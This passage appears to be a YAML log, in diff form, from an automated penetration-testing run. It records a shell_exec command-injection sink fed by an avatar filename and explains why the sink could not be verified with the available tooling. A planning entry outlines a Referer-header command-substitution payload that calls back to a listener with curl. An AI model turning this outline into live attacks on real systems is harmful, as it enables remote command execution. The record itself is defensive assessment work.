+    file upload (POST /user/avatar/{id}), where the extension is derived verbatim
+    from the client-supplied filename via getClientOriginalExtension() (seen in the
+    source comment directly above resizeAvatar, demonstrating a shell-metacharacter-laden
+    extension). The URL-based avatar route fixes the extension to '.png', so it cannot
+    deliver the payload. The available http_request tool only supports form/urlencoded
+    or JSON bodies, not multipart file uploads with a crafted filename/Content-Disposition,
+    so there is no way with the available tooling to place an attacker-controlled,
+    metacharacter-containing value into the stored avatar field that reaches line
+    195. Without that capability the sink cannot be reached and no request/control
+    proving command execution can be sent. The assessment's own description (Referer
+    header injection on / and /post/{post}) does not match this evidence location
+    either, so it cannot substitute. This is a missing capability (no multipart/filename
+    control in the tool), not merely a missing recipe, so the finding remains unverified
+    for this specific location.
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - Source confirms shell_exec($command) at line ~195 concatenates an unsanitized
+    $avatar filename into a convert command.
+  - The attacker-controlled extension needed to inject shell metacharacters is only
+    settable via multipart file upload (uploadAvatar, line ~99), which the available
+    http_request tool cannot perform (no multipart/filename support).
+  - The SSRF-based avatar-from-url route fixes the extension to '.png', preventing
+    injection through that path.
+  - The assessment's described vector (Referer header on / and /post/{post}) is a
+    different code location than the cited UserController.php:195 evidence location
+    and was not evaluated here per instructions to test only the cited location.
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-002-c655d70cc89cffb2
+    - T-002-f918fef67a42dbaf
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 1
+      status: observed
+      review: 1
+      summary: Confirms the shell_exec sink at line 195 builds its command from the
+        stored avatar field with no escaping.
+    - step: 3
+      status: observed
+      review: 1
+      summary: Shows uploadAvatar derives the stored filename extension from getClientOriginalExtension(),
+        the only path giving attacker-controlled metacharacters into the field read
+        at line 195.
+    - step: 5
+      status: observed
+      review: 1
+      summary: Shows the URL-based avatar route fixes the extension to '.png', so
+        it cannot deliver a metacharacter payload to the sink, narrowing the reachable
+        path to multipart upload only.
+  selection_reason: null
+  run_plan:
+    position: 3
+    approach: As unauthenticated [redacted], GET / with Referer header containing
+      a command-substitution payload reaching the callback listener (e.g. curl to
+      listener); observe callback listener hit confirming command execution as web
+      [redacted].
+    needs:
+    - confirmation trackingEnabled is true in this deployment
+    builds_on: []
+    shared_preparations: []
+  target_location:
+    source_file: src/Controller/UserController.php
+    source_line: null
+  request_sources:
+  - assessment
+  timing:
+    started: '2026-12-27T21:06:23.452579Z'
+    finished: '2026-12-27T21:07:51.599378Z'
+  readiness: ready
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
